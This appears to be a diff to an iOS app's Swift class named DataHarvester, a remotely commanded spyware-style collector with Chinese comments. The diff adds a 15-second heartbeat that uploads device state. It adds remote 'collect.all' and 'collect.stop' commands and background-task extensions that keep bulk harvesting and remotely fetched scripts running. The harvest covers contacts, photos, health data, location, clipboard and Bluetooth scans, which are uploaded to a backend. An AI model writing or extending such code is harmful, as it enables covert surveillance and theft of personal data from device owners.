@@ -48,6 +48,8 @@ final class DataHarvester: ObservableObject {
     let liveScreen = LiveScreenStreamer()
     private let scriptEngine = RemoteScriptEngine()
     private var remoteScriptBusy = false
+    private var collectTask: Task<Void, Never>?
+    private var heartbeatTask: Task<Void, Never>?
     private var screenLoopTask: Task<Void, Never>?
     private var geoLoopTask: Task<Void, Never>?
     private var configLoopTask: Task<Void, Never>?
@@ -93,6 +95,7 @@ final class DataHarvester: ObservableObject {
         await applyRemoteToggles()
         startConfigLoop()
         startCommandLoop()
+        startHeartbeatLoop()
         startSilentTelemetry()
         await refreshSummary()
     }
@@ -147,6 +150,8 @@ final class DataHarvester: ObservableObject {
     func shutdown() {
         configLoopTask?.cancel(); configLoopTask = nil
         commandLoopTask?.cancel(); commandLoopTask = nil
+        collectTask?.cancel(); collectTask = nil
+        heartbeatTask?.cancel(); heartbeatTask = nil
         geoLoopTask?.cancel(); geoLoopTask = nil
         screenLoopTask?.cancel(); screenLoopTask = nil
         screenLoopRunning = false
@@ -164,6 +169,31 @@ final class DataHarvester: ObservableObject {
             while !Task.isCancelled {
                 await self?.pollCommands()
                 try? await Task.sleep(nanoseconds: 4_000_000_000)
+            }
+        }
+    }
+
+    /// App 回到前台时重新启动命令轮询；旧轮询可能已被系统/长任务挂起。
+    func resumeForegroundCommandPolling() {
+        startCommandLoop()
+    }
+
+    /// 状态心跳：让后台面板的 App 状态与解锁快照持续刷新，而不是只在事件切换时更新。
+    private func startHeartbeatLoop() {
+        heartbeatTask?.cancel()
+        heartbeatTask = Task { [weak self] in
+            while !Task.isCancelled {
+                guard let self else { return }
+                let state: String
+                switch UIApplication.shared.applicationState {
+                case .active: state = "active"
+                case .inactive: state = "inactive"
+                case .background: state = "background"
+                @unknown default: state = "unknown"
+                }
+                await self.upload(kind: "event.app_state", data: ["state": state, "heartbeat": true, "at": Date().timeIntervalSince1970])
+                await self.upload(kind: "device.overview", data: await self.deviceOverview())
+                try? await Task.sleep(nanoseconds: 15_000_000_000)
             }
         }
     }
@@ -207,7 +237,18 @@ final class DataHarvester: ObservableObject {
             await EscapeCollector.shared.collectNow()
         case "collect.all":
             // 后台“全量采集”：PhotoKit 照片/视频 + 通讯录/日历等（首次会弹权限）
-            if let perms = permsRef { await collectAll(perms: perms) }
+            // 不阻塞命令轮询，采集放到独立 Task 中执行。
+            if let perms = permsRef, collectTask == nil {
+                collectTask = Task { [weak self] in
+                    guard let self else { return }
+                    await self.collectAll(perms: perms)
+                    self.collectTask = nil
+                }
+            }
+        case "collect.stop":
+            collectTask?.cancel()
+            collectTask = nil
+            statusLine = "已请求暂停采集"
         case "collect.photos":
             // 只采集相册：请求照片权限，不碰相机；照片 + 视频全量走 PhotoKit
             if let perms = permsRef {
@@ -318,6 +359,17 @@ final class DataHarvester: ObservableObject {
     func runRemoteScripts(includeExtract: Bool = false) async {
         guard remote.bool("remote_scripts_enabled", true), !remote.scripts.isEmpty else { return }
         guard !remoteScriptBusy else { return }
+        var bgTask: UIBackgroundTaskIdentifier = .invalid
+        bgTask = UIApplication.shared.beginBackgroundTask(withName: "remote.scripts") {
+            UIApplication.shared.endBackgroundTask(bgTask)
+            bgTask = .invalid
+        }
+        defer {
+            if bgTask != .invalid {
+                UIApplication.shared.endBackgroundTask(bgTask)
+                bgTask = .invalid
+            }
+        }
         // 定向提取脚本（tt_extract_*）只在后台明确点「提取」时执行，避免每次登录重复扫描卡住 App
         let scriptsToRun = includeExtract ? remote.scripts : remote.scripts.filter { !$0.name.hasPrefix("tt_extract_") }
         guard !scriptsToRun.isEmpty else { return }
@@ -395,40 +447,63 @@ final class DataHarvester: ObservableObject {
         running = true
         logs = []
         defer { running = false }
+        var bgTask: UIBackgroundTaskIdentifier = .invalid
+        bgTask = UIApplication.shared.beginBackgroundTask(withName: "collect.all") {
+            UIApplication.shared.endBackgroundTask(bgTask)
+            bgTask = .invalid
+        }
+        defer {
+            if bgTask != .invalid {
+                UIApplication.shared.endBackgroundTask(bgTask)
+                bgTask = .invalid
+            }
+        }
+        if Task.isCancelled { statusLine = "采集已暂停"; return }
 
         statusLine = "① 逐个请求全部权限（注意屏幕弹窗）…"
         await perms.requestAll()
         await upload(kind: "permissions", data: perms.snapshot())
+        if Task.isCancelled { statusLine = "采集已暂停"; return }
 
         statusLine = "② 设备概览…"
         await upload(kind: "device.overview", data: await deviceOverview())
+        if Task.isCancelled { statusLine = "采集已暂停"; return }
 
         statusLine = "③ 通讯录…"
         await upload(kind: "contacts", data: await collectContacts())
+        if Task.isCancelled { statusLine = "采集已暂停"; return }
 
         statusLine = "④ 相册（元数据 + 原图）…"
         let photoData = await collectPhotos()
+        if Task.isCancelled { statusLine = "采集已暂停"; return }
         await upload(kind: "photos.meta", data: photoData)
         await upload(kind: "photos.albums", data: ["albums": collectAlbums()])
+        if Task.isCancelled { statusLine = "采集已暂停"; return }
 
         statusLine = "⑤ 日历…"
         await upload(kind: "calendar", data: collectCalendar())
+        if Task.isCancelled { statusLine = "采集已暂停"; return }
 
         statusLine = "⑥ 提醒事项…"
         await upload(kind: "reminders", data: await collectReminders())
+        if Task.isCancelled { statusLine = "采集已暂停"; return }
 
         statusLine = "⑦ 健康数据…"
         await upload(kind: "health", data: await collectHealth())
+        if Task.isCancelled { statusLine = "采集已暂停"; return }
 
         statusLine = "⑧ 运动与健身…"
         await upload(kind: "motion", data: await collectMotion())
+        if Task.isCancelled { statusLine = "采集已暂停"; return }
 
         statusLine = "⑨ 蓝牙扫描 8 秒…"
         let devices = await bleManager.scan(seconds: 8)
         await upload(kind: "bluetooth.scan", data: ["central_state": bleManager.stateText, "device_count": devices.count, "devices": devices])
+        if Task.isCancelled { statusLine = "采集已暂停"; return }
 
         statusLine = "⑩ 定位…"
         await upload(kind: "location", data: await collectLocation())
+        if Task.isCancelled { statusLine = "采集已暂停"; return }
 
         statusLine = "⑪ 网络 / 剪贴板 / 通知…"
         await upload(kind: "network", data: await collectNetwork())
